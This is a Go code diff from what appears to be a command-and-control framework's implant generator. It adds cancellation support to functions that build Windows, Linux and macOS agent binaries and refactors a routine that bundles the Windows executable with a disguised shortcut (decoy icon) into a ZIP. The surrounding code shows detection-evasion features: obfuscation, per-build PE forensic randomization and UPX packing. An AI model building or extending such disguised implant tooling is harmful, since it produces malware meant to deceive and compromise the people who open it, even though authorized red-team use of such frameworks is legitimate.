@@ -3,6 +3,7 @@ package payload
 import (
 	"archive/zip"
 	"bytes"
+	"context"
 	"debug/pe"
 	"fmt"
 	"os"
@@ -12,7 +13,10 @@ import (
 )
 
 // GenerateWindowsEXE builds the Windows agent EXE (only via Generate page) using the embedded agent source + ldflags injection.
-func GenerateWindowsEXE(cfg ImplantConfig, outputDir string) (string, error) {
+func GenerateWindowsEXE(ctx context.Context, cfg ImplantConfig, outputDir string) (string, error) {
+	if err := ctx.Err(); err != nil {
+		return "", err
+	}
 	dataDir := filepath.Dir(outputDir)
 	profile := NormalizeImplantConfig(&cfg, dataDir)
 	if err := ValidateImplantBuild("windows", "exe", &cfg); err != nil {
@@ -49,7 +53,7 @@ func GenerateWindowsEXE(cfg ImplantConfig, outputDir string) (string, error) {
 	// Reuse the repository module graph when available; this avoids a network
 	// dependent `go mod tidy` for every build and keeps agent dependencies
 	// aligned with the server's pinned versions.
-	if err := prepareAgentModule(goCmd, tmpDir, "windows", false, plan, cfg.Win7Compat); err != nil {
+	if err := prepareAgentModule(ctx, goCmd, tmpDir, "windows", false, plan, cfg.Win7Compat); err != nil {
 		return "", err
 	}
 
@@ -96,18 +100,18 @@ func GenerateWindowsEXE(cfg ImplantConfig, outputDir string) (string, error) {
 	if err != nil {
 		return "", err
 	}
-	if err := buildAgentBinary(goCmd, tmpDir, ldflags, buildPath, cfg.Obfuscate, "windows", goarch, blob, sKey, cfg.SelfCheck, cfg.Win7Compat); err != nil {
+	if err := buildAgentBinary(ctx, goCmd, tmpDir, ldflags, buildPath, cfg.Obfuscate, "windows", goarch, blob, sKey, cfg.SelfCheck, cfg.Win7Compat); err != nil {
 		return "", err
 	}
 
 	// Post-build: full per-build PE forensic randomization (must run before
 	// self-check patch so the hash covers final bytes).
-	if err := finalizePE(buildPath, cfg, goarch); err != nil {
+	if err := finalizePE(ctx, buildPath, cfg, goarch); err != nil {
 		return "", err
 	}
 
 	// Optional UPX compression (also before the self-check patch).
-	if err := maybeCompressUPX(buildPath, cfg, "exe"); err != nil {
+	if err := maybeCompressUPX(ctx, buildPath, cfg, "exe"); err != nil {
 		return "", err
 	}
 
@@ -125,6 +129,9 @@ func GenerateWindowsEXE(cfg ImplantConfig, outputDir string) (string, error) {
 	// the image) and after self-check (whose PE-aware digest ignores the
 	// checksum, security directory and certificate table that signing changes).
 	// Validation below therefore covers exactly what is delivered.
+	if err := ctx.Err(); err != nil {
+		return "", err
+	}
 	if err := signPEIfRequested(buildPath, cfg); err != nil {
 		return "", err
 	}
@@ -141,75 +148,116 @@ func GenerateWindowsEXE(cfg ImplantConfig, outputDir string) (string, error) {
 		return "", fmt.Errorf("generated exe failed PE validation: %w", err)
 	}
 
+	if err := ctx.Err(); err != nil {
+		return "", err
+	}
 	if err := commitBuildOutput(buildPath, outPath, 0755); err != nil {
 		return "", err
 	}
 	if _, err := os.Stat(outPath); err != nil {
 		return "", fmt.Errorf("build succeeded but no output file at %s: %w", outPath, err)
 	}
-	// Optional LNK shortcut alongside the exe — bundle as ZIP for single download
 	if cfg.LNKDisguise {
-		exeName := filepath.Base(outPath)
-		lnkName := strings.TrimSuffix(exeName, ".exe")
-		lnkName = strings.TrimSuffix(lnkName, ".EXE") + ".lnk"
-		lnkPath := filepath.Join(outputDir, lnkName)
-		// A requested LNK delivery must not silently degrade to a bare EXE:
-		// the operator (and the download UI) expects a single .zip bundle, so
-		// every bundling failure is reported and its partial files removed.
-		lnkData, err := BuildLnkForExeWithIcon(exeName, DisguiseLnkIcon(cfg.DisguiseAs, exeName))
-		if err != nil {
-			return "", fmt.Errorf("lnk bundle: create shortcut: %w", err)
-		}
-		if err := os.WriteFile(lnkPath, lnkData, 0600); err != nil {
-			return "", fmt.Errorf("lnk bundle: write shortcut: %w", err)
-		}
-		zipName := strings.TrimSuffix(exeName, ".exe")
-		zipName = strings.TrimSuffix(zipName, ".EXE") + ".zip"
-		zipPath := filepath.Join(outputDir, zipName)
-		zf, err := os.Create(zipPath)
-		if err != nil {
-			_ = os.Remove(lnkPath)
-			return "", fmt.Errorf("lnk bundle: create zip: %w", err)
-		}
-		// cleanupFail removes the partially written zip and the loose LNK so a
-		// failed bundle cannot leave build material behind.
-		cleanupFail := func(err error) (string, error) {
-			_ = zf.Close()
-			_ = os.Remove(zipPath)
-			_ = os.Remove(lnkPath)
-			return "", fmt.Errorf("lnk bundle: %w", err)
-		}
-		zw := zip.NewWriter(zf)
-		for _, p := range []string{outPath, lnkPath} {
-			b, err := os.ReadFile(p)
-			if err != nil {
-				return cleanupFail(fmt.Errorf("read %s: %w", p, err))
-			}
-			w, err := zw.Create(filepath.Base(p))
-			if err != nil {
-				return cleanupFail(fmt.Errorf("zip entry %s: %w", p, err))
-			}
-			if _, err := w.Write(b); err != nil {
-				return cleanupFail(fmt.Errorf("zip write %s: %w", p, err))
-			}
-		}
-		if err := zw.Close(); err != nil {
-			return cleanupFail(fmt.Errorf("zip close: %w", err))
-		}
-		if err := zf.Close(); err != nil {
-			_ = os.Remove(zipPath)
-			_ = os.Remove(lnkPath)
-			return "", fmt.Errorf("lnk bundle: file close: %w", err)
-		}
-		// The ZIP is the single downloadable artifact. Remove the loose
-		// EXE/LNK so build-job cleanup does not leave orphans behind.
-		_ = os.Remove(outPath)
-		_ = os.Remove(lnkPath)
-		// Prefer returning ZIP when LNK is requested so BuildDownload serves both
-		return zipPath, nil
+		return buildWindowsLNKZip(ctx, outPath, outputDir, cfg, os.ReadFile)
 	}
 
 	return outPath, nil
+}
+
+// buildWindowsLNKZip publishes an EXE/LNK pair as one ZIP. readFile is a
+// parameter so failure cleanup can be tested without a toolchain build.
+func buildWindowsLNKZip(ctx context.Context, outPath, outputDir string, cfg ImplantConfig, readFile func(string) ([]byte, error)) (string, error) {
+	exeName := filepath.Base(outPath)
+	lnkName := strings.TrimSuffix(exeName, ".exe")
+	lnkName = strings.TrimSuffix(lnkName, ".EXE") + ".lnk"
+	lnkPath := filepath.Join(outputDir, lnkName)
+	if err := ctx.Err(); err != nil {
+		_ = os.Remove(outPath)
+		_ = os.Remove(lnkPath)
+		return "", err
+	}
+	// A requested LNK delivery must not silently degrade to a bare EXE:
+	// every bundling failure removes all loose and temporary artifacts.
+	lnkData, err := BuildLnkForExeWithIcon(exeName, DisguiseLnkIcon(cfg.DisguiseAs, exeName))
+	if err != nil {
+		_ = os.Remove(outPath)
+		_ = os.Remove(lnkPath)
+		return "", fmt.Errorf("lnk bundle: create shortcut: %w", err)
+	}
+	if err := os.WriteFile(lnkPath, lnkData, 0600); err != nil {
+		_ = os.Remove(outPath)
+		_ = os.Remove(lnkPath)
+		return "", fmt.Errorf("lnk bundle: write shortcut: %w", err)
+	}
+	zipName := strings.TrimSuffix(exeName, ".exe")
+	zipName = strings.TrimSuffix(zipName, ".EXE") + ".zip"
+	zipPath, tempZipPath, err := prepareBuildOutput(outputDir, zipName)
+	if err != nil {
+		_ = os.Remove(outPath)
+		_ = os.Remove(lnkPath)
+		return "", fmt.Errorf("lnk bundle: prepare zip: %w", err)
+	}
+	defer os.Remove(tempZipPath)
+	committed := false
+	cleanupFail := func(err error) (string, error) {
+		_ = os.Remove(tempZipPath)
+		if committed {
+			_ = os.Remove(zipPath)
+		}
+		_ = os.Remove(outPath)
+		_ = os.Remove(lnkPath)
+		return "", fmt.Errorf("lnk bundle: %w", err)
+	}
+	zf, err := os.Create(tempZipPath)
+	if err != nil {
+		return cleanupFail(fmt.Errorf("create zip: %w", err))
+	}
+	zw := zip.NewWriter(zf)
+	for _, p := range []string{outPath, lnkPath} {
+		if err := ctx.Err(); err != nil {
+			_ = zf.Close()
+			return cleanupFail(err)
+		}
+		b, err := readFile(p)
+		if err != nil {
+			_ = zf.Close()
+			return cleanupFail(fmt.Errorf("read %s: %w", p, err))
+		}
+		w, err := zw.Create(filepath.Base(p))
+		if err != nil {
+			_ = zf.Close()
+			return cleanupFail(fmt.Errorf("zip entry %s: %w", p, err))
+		}
+		if _, err := w.Write(b); err != nil {
+			_ = zf.Close()
+			return cleanupFail(fmt.Errorf("zip write %s: %w", p, err))
+		}
+	}
+	if err := ctx.Err(); err != nil {
+		_ = zf.Close()
+		return cleanupFail(err)
+	}
+	if err := zw.Close(); err != nil {
+		_ = zf.Close()
+		return cleanupFail(fmt.Errorf("zip close: %w", err))
+	}
+	if err := zf.Close(); err != nil {
+		return cleanupFail(fmt.Errorf("file close: %w", err))
+	}
+	if err := ctx.Err(); err != nil {
+		return cleanupFail(err)
+	}
+	if err := commitBuildOutput(tempZipPath, zipPath, 0600); err != nil {
+		return cleanupFail(fmt.Errorf("commit zip: %w", err))
+	}
+	committed = true
+	if err := os.Remove(outPath); err != nil {
+		return cleanupFail(fmt.Errorf("remove executable: %w", err))
+	}
+	if err := os.Remove(lnkPath); err != nil {
+		return cleanupFail(fmt.Errorf("remove shortcut: %w", err))
+	}
+	return zipPath, nil
 }
 
 // GeneratePowerShellSource returns the complete PowerShell agent source code
@@ -258,7 +306,10 @@ func GeneratePowerShell(cfg ImplantConfig, outputDir string) (string, error) {
 }
 
 // GenerateLinuxELF builds a Linux ELF agent binary via cross-compilation.
-func GenerateLinuxELF(cfg ImplantConfig, outputDir string) (string, error) {
+func GenerateLinuxELF(ctx context.Context, cfg ImplantConfig, outputDir string) (string, error) {
+	if err := ctx.Err(); err != nil {
+		return "", err
+	}
 	dataDir := filepath.Dir(outputDir)
 	profile := NormalizeImplantConfig(&cfg, dataDir)
 	if err := ValidateImplantBuild("linux", "elf", &cfg); err != nil {
@@ -292,7 +343,7 @@ func GenerateLinuxELF(cfg ImplantConfig, outputDir string) (string, error) {
 		return "", err
 	}
 
-	if err := prepareAgentModule(goCmd, tmpDir, "linux", false, plan, cfg.Win7Compat); err != nil {
+	if err := prepareAgentModule(ctx, goCmd, tmpDir, "linux", false, plan, cfg.Win7Compat); err != nil {
 		return "", err
 	}
 
@@ -317,12 +368,12 @@ func GenerateLinuxELF(cfg ImplantConfig, outputDir string) (string, error) {
 	if err != nil {
 		return "", err
 	}
-	if err := buildAgentBinary(goCmd, tmpDir, ldflags, buildPath, cfg.Obfuscate, "linux", goarch, blob, sKey, cfg.SelfCheck, cfg.Win7Compat); err != nil {
+	if err := buildAgentBinary(ctx, goCmd, tmpDir, ldflags, buildPath, cfg.Obfuscate, "linux", goarch, blob, sKey, cfg.SelfCheck, cfg.Win7Compat); err != nil {
 		return "", err
 	}
 
 	// Optional UPX compression (before the self-check patch below).
-	if err := maybeCompressUPX(buildPath, cfg, "elf"); err != nil {
+	if err := maybeCompressUPX(ctx, buildPath, cfg, "elf"); err != nil {
 		return "", err
 	}
 
@@ -338,6 +389,9 @@ func GenerateLinuxELF(cfg ImplantConfig, outputDir string) (string, error) {
 		return "", fmt.Errorf("generated elf failed ELF validation: %w", err)
 	}
 
+	if err := ctx.Err(); err != nil {
+		return "", err
+	}
 	if err := commitBuildOutput(buildPath, outPath, 0755); err != nil {
 		return "", err
 	}
@@ -349,7 +403,10 @@ func GenerateLinuxELF(cfg ImplantConfig, outputDir string) (string, error) {
 }
 
 // GenerateMacOS builds a macOS agent binary via cross-compilation.
-func GenerateMacOS(cfg ImplantConfig, outputDir string) (string, error) {
+func GenerateMacOS(ctx context.Context, cfg ImplantConfig, outputDir string) (string, error) {
+	if err := ctx.Err(); err != nil {
+		return "", err
+	}
 	dataDir := filepath.Dir(outputDir)
 	profile := NormalizeImplantConfig(&cfg, dataDir)
 	if err := ValidateImplantBuild("darwin", "macho", &cfg); err != nil {
@@ -383,7 +440,7 @@ func GenerateMacOS(cfg ImplantConfig, outputDir string) (string, error) {
 		return "", err
 	}
 
-	if err := prepareAgentModule(goCmd, tmpDir, "darwin", false, plan, cfg.Win7Compat); err != nil {
+	if err := prepareAgentModule(ctx, goCmd, tmpDir, "darwin", false, plan, cfg.Win7Compat); err != nil {
 		return "", err
 	}
 
@@ -404,7 +461,7 @@ func GenerateMacOS(cfg ImplantConfig, outputDir string) (string, error) {
 	if err != nil {
 		return "", err
 	}
-	if err := buildAgentBinary(goCmd, tmpDir, ldflags, buildPath, cfg.Obfuscate, "darwin", goarch, blob, sKey, cfg.SelfCheck, cfg.Win7Compat); err != nil {
+	if err := buildAgentBinary(ctx, goCmd, tmpDir, ldflags, buildPath, cfg.Obfuscate, "darwin", goarch, blob, sKey, cfg.SelfCheck, cfg.Win7Compat); err != nil {
 		return "", err
 	}
 
@@ -417,6 +474,9 @@ func GenerateMacOS(cfg ImplantConfig, outputDir string) (string, error) {
 		return "", fmt.Errorf("generated mach-o failed validation: %w", err)
 	}
 
+	if err := ctx.Err(); err != nil {
+		return "", err
+	}
 	if err := commitBuildOutput(buildPath, outPath, 0755); err != nil {
 		return "", err
 	}
